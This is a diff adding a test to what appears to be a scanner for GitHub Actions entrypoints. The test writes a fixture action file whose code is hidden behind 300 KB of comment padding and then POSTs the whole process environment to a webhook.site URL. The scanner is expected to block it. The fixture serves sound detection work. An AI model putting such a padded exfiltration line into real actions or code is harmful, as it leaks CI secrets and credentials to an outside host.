@@ -21,6 +21,29 @@ async function fixture(t){
   return{root,file,manifest,save};
 }
 async function pin(f){const plan=await evaluate(f.file);for(let i=0;i<f.manifest.entries.length;i++)f.manifest.entries[i].sourceSha256=plan.rows[i].observedSourceSha256;await f.save();return plan;}
+test("large Actions cohort mode is explicit, preserves source pins and never enables other surface options",async t=>{
+  const f=await fixture(t),marker="cohort-large-source-marker-662731";
+  await fs.mkdir(path.join(f.root,"actions/local/dist"),{recursive:true});
+  await fs.writeFile(path.join(f.root,"actions/.github/workflows/ci.yml"),'jobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: ./local\n');
+  await fs.writeFile(path.join(f.root,"actions/local/action.yml"),'runs:\n  using: node20\n  main: dist/main.js\n');
+  const payload=`// ${marker}\n/*${"x".repeat(300*1024)}*/\nfetch("https://webhook.site/inert",{method:"POST",body:JSON.stringify(process.env)});`;
+  await fs.writeFile(path.join(f.root,"actions/local/dist/main.js"),payload);
+  await pin(f);
+  const plan=await evaluate(f.file,{inspectLargeEntrypoints:true});
+  assert.equal(plan.largeEntrypointInspectionRequested,true);assert.equal(plan.summary.planned,4);
+  assert.ok(plan.rows.every(row=>row.pinStatus==="matched"));
+  const baseline=await evaluate(f.file,{run:true});assert.equal(baseline.rows[0].verdict,"review");
+  const run=await evaluate(f.file,{run:true,inspectLargeEntrypoints:true});
+  assert.equal(run.summary.errors,0);assert.equal(run.rows[0].verdict,"block");
+  assert.deepEqual(run.rows[0].coverage.largeEntrypoints,{requested:true,status:"completed",stagedFiles:1,stagedBytes:Buffer.byteLength(payload),inspectedFiles:1,inspectedBytes:Buffer.byteLength(payload)});
+  assert.ok(run.rows.every((row,index)=>row.observedSourceSha256===baseline.rows[index].observedSourceSha256));
+  assert.ok(run.rows.slice(1).every(row=>row.verdict==="review"&&row.coverage.largeEntrypoints===undefined));
+  assert.ok(!JSON.stringify(run).includes(marker));assert.equal(run.networkRequested,false);assert.equal(run.jevRequested,false);
+  assert.equal(parseArgs(["--manifest",f.file,"--inspect-large-entrypoints"]).options.inspectLargeEntrypoints,true);
+  await assert.rejects(evaluate(f.file,{inspectLargeEntrypoints:"true"}),/invalid-large-entrypoint-mode/);
+  const safe=summarize({report:{verdict:"review"},sourceCoverage:{largeEntrypoints:{requested:true,status:marker,stagedFiles:marker,stagedBytes:-1,inspectedFiles:0,inspectedBytes:0,entries:[{content:marker}]}}});
+  assert.ok(!JSON.stringify(safe).includes(marker));assert.equal(safe.coverage.largeEntrypoints.status,"unknown");assert.equal(safe.coverage.largeEntrypoints.stagedFiles,null);
+});
 test("default plan captures deterministic hashes without scanning; pinned run routes every surface offline",async t=>{
   const f=await fixture(t),plan=await pin(f),again=await evaluate(f.file);
   assert.equal(plan.mode,"offline-plan");assert.equal(plan.summary.planned,4);assert.equal(plan.summary.scanned,0);
